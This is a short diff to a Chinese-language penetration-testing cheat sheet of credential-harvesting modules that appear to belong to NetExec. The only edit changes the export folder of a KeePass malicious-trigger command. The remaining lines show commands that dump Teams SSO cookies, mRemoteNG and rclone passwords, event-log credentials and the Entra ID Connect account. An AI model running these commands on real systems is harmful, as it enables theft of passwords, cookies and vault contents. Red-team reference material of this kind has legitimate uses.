@@ -56,7 +56,7 @@ done
 - `vnc -o NO_REMOTEOPS=True` 只读文件不碰注册表（免触发）
 - `mremoteng -o SHARE=C$ PASSWORD=<主密码> CUSTOM_PATH=<confCons.xml>` 解 mRemoteNG
 - `teams_localdb -o KILL=True` 先杀 Teams 再取 Cookies 库里的 `ssoauthcookie`
-- `keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH='C:\...\KeePass.config.xml' EXPORT_PATH=C:\Users\<USER>` —— 恶意触发器把库明文导出（ADD/CHECK/RESTART/POLL/CLEAN/ALL）
+- `keepass_trigger -o ACTION=ALL KEEPASS_CONFIG_PATH='C:\...\KeePass.config.xml' EXPORT_PATH=C:\Users\Public` —— 恶意触发器把库明文导出（ADD/CHECK/RESTART/POLL/CLEAN/ALL）
 - `eventlog_creds -o METHOD=Execute LIMIT=5000` 从 4688/Sysmon 日志里抠命令行凭据
 - `rclone` 解 `rclone.conf` 的混淆密码；`msol` 抠 Entra ID Connect 的 MSOL 账号
 - `snipped`/`recent_files`/`notepad++` 取最近截图/改动文件/未保存笔记
